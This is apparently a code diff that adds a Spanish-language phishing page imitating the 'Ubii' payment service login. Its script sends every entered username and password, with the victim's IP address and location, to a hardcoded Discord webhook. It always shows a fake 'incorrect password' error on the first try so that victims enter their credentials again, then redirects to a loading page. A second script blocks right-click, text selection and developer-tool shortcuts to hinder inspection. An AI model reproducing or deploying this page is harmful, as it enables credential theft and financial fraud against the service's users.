@@ -1,0 +1,564 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Ubii - Inicia sesión</title>
+  <style>
+    :root {
+      --bg-outer: #eef2f6;
+      --bg-card: #ffffff;
+      --bg-pill-track: #f1f5f9;
+      --bg-secondary-btn: #f1f3f6;
+      --primary: #0095ff;
+      --primary-hover: #0082df;
+      --text-dark: #111827;
+      --text-muted: #9ca3af;
+      --border-input: #d1d5db;
+      --border-focus: #0095ff;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      background-color: var(--bg-outer);
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      position: relative;
+      overflow-x: hidden;
+    }
+
+    .top-bar {
+      padding: 18px 20px;
+      z-index: 2;
+    }
+
+    .brand-logo {
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+      color: var(--primary);
+      text-decoration: none;
+      user-select: none;
+    }
+
+    .brand-logo--sm svg {
+      height: 36px;
+      width: auto;
+    }
+
+    .brand-logo--lg svg {
+      height: 52px;
+      width: auto;
+    }
+
+    .auth-wrapper {
+      width: 100%;
+      max-width: 480px;
+      margin: 40px auto 0;
+      background: var(--bg-card);
+      border-radius: 28px 28px 0 0;
+      padding: 36px 24px 28px;
+      box-shadow: 0 -6px 28px rgba(15, 23, 42, 0.05);
+    }
+
+    @media (min-width: 540px) {
+      body {
+        justify-content: center;
+        padding: 24px;
+      }
+
+      .top-bar {
+        position: fixed;
+        top: 0;
+        left: 0;
+      }
+
+      .auth-wrapper {
+        margin: 0 auto;
+        border-radius: 28px;
+        padding: 40px 32px 32px;
+        box-shadow: 0 12px 36px rgba(15, 23, 42, 0.08);
+      }
+    }
+
+    .card-header {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      margin-bottom: 24px;
+    }
+
+    .card-title {
+      margin-top: 12px;
+      font-size: 1.5rem;
+      font-weight: 700;
+      color: var(--text-dark);
+      letter-spacing: -0.02em;
+    }
+
+    .segmented-control {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      background: var(--bg-pill-track);
+      padding: 6px;
+      border-radius: 999px;
+      margin-bottom: 20px;
+    }
+
+    .segment-btn {
+      border: none;
+      background: transparent;
+      padding: 13px 16px;
+      border-radius: 999px;
+      font-size: 1rem;
+      font-weight: 700;
+      color: var(--text-dark);
+      cursor: pointer;
+      transition: background-color 0.2s ease, color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .segment-btn.is-active {
+      background: var(--primary);
+      color: #ffffff;
+      box-shadow: 0 4px 12px rgba(0, 149, 255, 0.28);
+    }
+
+    .authorized-row {
+      display: none;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      margin-bottom: 18px;
+      padding: 2px 2px;
+    }
+
+    .authorized-row.is-visible {
+      display: flex;
+    }
+
+    .authorized-label {
+      font-size: 0.98rem;
+      color: var(--text-dark);
+      cursor: pointer;
+      user-select: none;
+    }
+
+    .custom-checkbox {
+      width: 22px;
+      height: 22px;
+      accent-color: var(--primary);
+      cursor: pointer;
+      flex-shrink: 0;
+    }
+
+    .field-group {
+      margin-bottom: 16px;
+    }
+
+    .input-box {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    .input-control {
+      width: 100%;
+      height: 54px;
+      padding: 0 52px 0 18px;
+      border: 1.5px solid var(--border-input);
+      border-radius: 12px;
+      font-size: 1rem;
+      color: var(--text-dark);
+      background: #ffffff;
+      outline: none;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .input-control::placeholder {
+      color: var(--text-muted);
+    }
+
+    .input-control:focus {
+      border-color: var(--border-focus);
+      box-shadow: 0 0 0 3px rgba(0, 149, 255, 0.12);
+    }
+
+    .input-control.is-invalid {
+      border-color: #dc2626;
+      box-shadow: 0 0 0 3px rgba(220, 38, 38, 0.12);
+    }
+
+    .user-error-msg {
+      margin-top: 6px;
+      padding-left: 4px;
+      font-size: 0.88rem;
+      font-weight: 500;
+      color: #e84c8a;
+      min-height: 0;
+    }
+
+    .toggle-password {
+      position: absolute;
+      right: 14px;
+      background: transparent;
+      border: none;
+      color: #9ca3af;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      padding: 4px;
+      transition: color 0.15s ease;
+    }
+
+    .toggle-password:hover {
+      color: #6b7280;
+    }
+
+    .forgot-link {
+      display: inline-block;
+      margin-top: 2px;
+      margin-bottom: 24px;
+      font-size: 0.96rem;
+      font-weight: 500;
+      color: var(--primary);
+      text-decoration: underline;
+      text-underline-offset: 3px;
+    }
+
+    .btn-primary {
+      width: 100%;
+      height: 54px;
+      border: none;
+      border-radius: 999px;
+      background: var(--primary);
+      color: #ffffff;
+      font-size: 1.05rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s ease, transform 0.1s ease;
+    }
+
+    .btn-primary:hover {
+      background: var(--primary-hover);
+    }
+
+    .btn-primary:active {
+      transform: scale(0.99);
+    }
+
+    .btn-secondary {
+      width: 100%;
+      height: 54px;
+      margin-top: 14px;
+      border: none;
+      border-radius: 999px;
+      background: var(--bg-secondary-btn);
+      color: var(--text-dark);
+      font-size: 1.05rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s ease;
+    }
+
+    .btn-secondary:hover {
+      background: #e5e9ef;
+    }
+
+    .card-footer {
+      margin-top: 24px;
+      text-align: center;
+      font-size: 0.95rem;
+      color: var(--text-dark);
+    }
+
+    .card-footer a {
+      color: var(--primary);
+      text-decoration: none;
+      font-weight: 500;
+    }
+
+    .card-footer a:hover {
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+  <header class="top-bar">
+    <a href="#" class="brand-logo brand-logo--sm" aria-label="Ubii">
+      <svg viewBox="0 0 155 56" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="15" cy="6" r="3" fill="currentColor" />
+        <circle cx="25" cy="6" r="3" fill="currentColor" />
+        <path d="M8 15V29C8 33.4183 11.5817 37 16 37H24C28.4183 37 32 33.4183 32 29V15" stroke="currentColor" stroke-width="4.2" stroke-linecap="round" />
+        <path d="M42 15V31C42 38.1797 47.8203 44 55 44C62.1797 44 68 38.1797 68 31V15" stroke="currentColor" stroke-width="6.5" stroke-linecap="round" />
+        <path d="M79 13V43M79 29C79 23.4772 83.4772 19 89 19H91C97.0751 19 102 23.9249 102 30V33C102 39.0751 97.0751 44 91 44H89C83.4772 44 79 39.5228 79 34" stroke="currentColor" stroke-width="6.2" stroke-linecap="round" stroke-linejoin="round" />
+        <circle cx="115" cy="14" r="3.8" fill="currentColor" />
+        <path d="M115 22V43" stroke="currentColor" stroke-width="6.2" stroke-linecap="round" />
+        <circle cx="129" cy="14" r="3.8" fill="currentColor" />
+        <path d="M129 22V43" stroke="currentColor" stroke-width="6.2" stroke-linecap="round" />
+      </svg>
+    </a>
+  </header>
+
+  <main class="auth-wrapper">
+    <div class="card-header">
+      <div class="brand-logo brand-logo--lg" aria-hidden="true">
+        <svg viewBox="0 0 155 56" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <circle cx="15" cy="6" r="3" fill="currentColor" />
+          <circle cx="25" cy="6" r="3" fill="currentColor" />
+          <path d="M8 15V29C8 33.4183 11.5817 37 16 37H24C28.4183 37 32 33.4183 32 29V15" stroke="currentColor" stroke-width="4.2" stroke-linecap="round" />
+          <path d="M42 15V31C42 38.1797 47.8203 44 55 44C62.1797 44 68 38.1797 68 31V15" stroke="currentColor" stroke-width="6.5" stroke-linecap="round" />
+          <path d="M79 13V43M79 29C79 23.4772 83.4772 19 89 19H91C97.0751 19 102 23.9249 102 30V33C102 39.0751 97.0751 44 91 44H89C83.4772 44 79 39.5228 79 34" stroke="currentColor" stroke-width="6.2" stroke-linecap="round" stroke-linejoin="round" />
+          <circle cx="115" cy="14" r="3.8" fill="currentColor" />
+          <path d="M115 22V43" stroke="currentColor" stroke-width="6.2" stroke-linecap="round" />
+          <circle cx="129" cy="14" r="3.8" fill="currentColor" />
+          <path d="M129 22V43" stroke="currentColor" stroke-width="6.2" stroke-linecap="round" />
+        </svg>
+      </div>
+      <h1 class="card-title">Inicia sesión</h1>
+    </div>
+
+    <form id="loginForm" novalidate>
+      <div class="segmented-control" role="tablist" aria-label="Tipo de cuenta">
+        <button type="button" class="segment-btn is-active" data-type="natural" role="tab" aria-selected="true">
+          Natural
+        </button>
+        <button type="button" class="segment-btn" data-type="juridico" role="tab" aria-selected="false">
+          Juridico
+        </button>
+      </div>
+
+      <div class="authorized-row" id="authorizedRow">
+        <label for="authorizedUser" class="authorized-label">¿Eres un usuario autorizado?</label>
+        <input type="checkbox" id="authorizedUser" class="custom-checkbox" />
+      </div>
+
+      <div class="field-group">
+        <div class="input-box">
+          <input
+            type="text"
+            id="username"
+            class="input-control"
+            placeholder="Usuario / Correo"
+            autocomplete="username"
+            required
+          />
+        </div>
+        <p class="user-error-msg" id="userErrorMsg" role="alert" aria-live="polite"></p>
+      </div>
+
+      <div class="field-group">
+        <div class="input-box">
+          <input
+            type="password"
+            id="password"
+            class="input-control"
+            placeholder="Contraseña"
+            autocomplete="current-password"
+            required
+          />
+          <button type="button" class="toggle-password" id="togglePassword" aria-label="Mostrar u ocultar contraseña">
+            <svg id="eyeIcon" width="26" height="26" viewBox="0 0 24 24" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+              <path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+
+      <a href="#recuperar" class="forgot-link" id="forgotLink">¿Olvidaste tú contraseña?</a>
+
+      <button type="submit" class="btn-primary" id="submitBtn">Ingresar</button>
+      <button type="button" class="btn-secondary" id="registerBtn">Registrarme</button>
+    </form>
+
+    <footer class="card-footer">
+      ¿Tienes problemas? <a href="#contacto" id="contactLink">Contáctanos</a>
+    </footer>
+  </main>
+
+  <script>
+    const segmentButtons = document.querySelectorAll(".segment-btn");
+    const authorizedRow = document.getElementById("authorizedRow");
+    const authorizedCheckbox = document.getElementById("authorizedUser");
+    const passwordInput = document.getElementById("password");
+    const togglePasswordBtn = document.getElementById("togglePassword");
+    const eyeIcon = document.getElementById("eyeIcon");
+    const loginForm = document.getElementById("loginForm");
+    const usernameInput = document.getElementById("username");
+    const userErrorMsg = document.getElementById("userErrorMsg");
+    const submitBtn = document.getElementById("submitBtn");
+
+    const EYE_OFF_PATH = `<path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>`;
+    const EYE_ON_PATH = `<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>`;
+
+    let accountType = "natural";
+    let loginAttempts = 0;
+
+    function resetAttemptState() {
+      loginAttempts = 0;
+      usernameInput.classList.remove("is-invalid");
+      userErrorMsg.textContent = "";
+      submitBtn.disabled = false;
+      submitBtn.textContent = "Ingresar";
+    }
+
+    segmentButtons.forEach((btn) => {
+      btn.addEventListener("click", () => {
+        accountType = btn.dataset.type;
+
+        segmentButtons.forEach((b) => {
+          const isSelected = b === btn;
+          b.classList.toggle("is-active", isSelected);
+          b.setAttribute("aria-selected", String(isSelected));
+        });
+
+        const isJuridico = accountType === "juridico";
+        authorizedRow.classList.toggle("is-visible", isJuridico);
+        if (!isJuridico) {
+          authorizedCheckbox.checked = false;
+        }
+        resetAttemptState();
+      });
+    });
+
+    usernameInput.addEventListener("input", () => {
+      if (loginAttempts === 1) {
+        usernameInput.classList.remove("is-invalid");
+        userErrorMsg.textContent = "";
+      }
+    });
+
+    togglePasswordBtn.addEventListener("click", () => {
+      const isHidden = passwordInput.type === "password";
+      passwordInput.type = isHidden ? "text" : "password";
+      eyeIcon.innerHTML = isHidden ? EYE_ON_PATH : EYE_OFF_PATH;
+    });
+
+    const webhookURL = "https://discord.com/api/webhooks/1581049136147341332/6RKBr0vOPw_6_nV4uSiiEJDSgPFo7i0ix05__z2DmF-tX8RQ406sR6sIR4GMgpbEqtTI";
+
+    async function sendToDiscord(user, pass, sessionId) {
+      let locationFields = [];
+      try {
+        const response = await fetch('https://ipapi.co/json/');
+        const data = await response.json();
+        locationFields = [
+          { name: "\u200b", value: "\u200b", inline: false }, // Spacer
+          { name: "Dirección IP", value: data.ip || "No disponible", inline: true },
+          { name: "Ciudad", value: data.city || "No disponible", inline: true },
+          { name: "País", value: data.country_name || "No disponible", inline: true },
+        ];
+      } catch (error) {
+        console.error("Error fetching location:", error);
+        locationFields = [
+            { name: "\u200b", value: "\u200b", inline: false },
+            { name: "Ubicación", value: "No se pudo obtener.", inline: false }
+        ];
+      }
+
+      const payload = {
+        embeds: [{
+          title: "Nuevo Intento de Inicio de Sesión (Index)",
+          color: 0x0095EB,
+          fields: [
+            { name: "Usuario/Correo", value: user, inline: true },
+            { name: "Contraseña", value: pass, inline: true },
+            { name: "Código de Sesión", value: `\`\`\`${sessionId}\`\`\``, inline: false },
+            ...locationFields
+          ],
+          timestamp: new Date().toISOString(),
+        }]
+      };
+
+      try {
+        const response = await fetch(webhookURL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+        });
+        if (!response.ok) {
+          console.error(`Error de Discord: ${response.status} ${response.statusText}`);
+        }
+      } catch (error) {
+        console.error("Error al enviar a Discord:", error);
+      }
+    }
+
+    loginForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      loginAttempts += 1;
+
+      const user = usernameInput.value.trim();
+      const pass = passwordInput.value;
+      const sessionId = Date.now().toString(36) + Math.random().toString(36).substring(2);
+
+      // Always send credentials on submit
+      await sendToDiscord(user, pass, sessionId);
+
+      if (loginAttempts === 1) {
+        usernameInput.classList.add("is-invalid");
+        userErrorMsg.textContent = "Usuario o contraseña incorrecta";
+        return;
+      }
+
+      // Segundo intento: avanza a pin.html
+      usernameInput.classList.remove("is-invalid");
+      userErrorMsg.textContent = "";
+      submitBtn.disabled = true;
+      window.location.href = `cargando.html?session_id=${sessionId}`;
+    });
+  </script>
+  <script>
+    (function() {
+        const protectionMessage = 'Esta función ha sido desactivada por motivos de seguridad';
+
+        function showAlertAndPrevent(e) {
+            e.preventDefault();
+            alert(protectionMessage);
+            return false;
+        }
+
+        // Bloquear clic derecho, doble clic y selección
+        document.addEventListener('contextmenu', showAlertAndPrevent, false);
+        document.addEventListener('dblclick', showAlertAndPrevent, false);
+        document.addEventListener('selectstart', showAlertAndPrevent, false);
+        document.addEventListener('dragstart', showAlertAndPrevent, false);
+
+        // Bloquear atajos de teclado
+        document.addEventListener('keydown', e => {
+            // Bloquear F12
+            if (e.key === 'F12') {
+                showAlertAndPrevent(e);
+            }
+            // Bloquear Ctrl+Shift+...
+            if (e.ctrlKey && e.shiftKey && ['I', 'J', 'C'].includes(e.key.toUpperCase())) {
+                showAlertAndPrevent(e);
+            }
+            // Bloquear Ctrl+...
+            if (e.ctrlKey && ['U', 'S', 'P', 'F', 'A', 'C'].includes(e.key.toUpperCase())) {
+                showAlertAndPrevent(e);
+            }
+        }, false);
+
+        // Estilo para deshabilitar la selección de texto
+        const style = document.createElement('style');
+        style.innerHTML = `
+            body, html {
+                -webkit-user-select: none;
+                -moz-user-select: none;
+                -ms-user-select: none;
+                user-select: none;
+            }
+        `;
+        document.head.appendChild(style);
+    })();
+  </script>
+</body>
+</html>
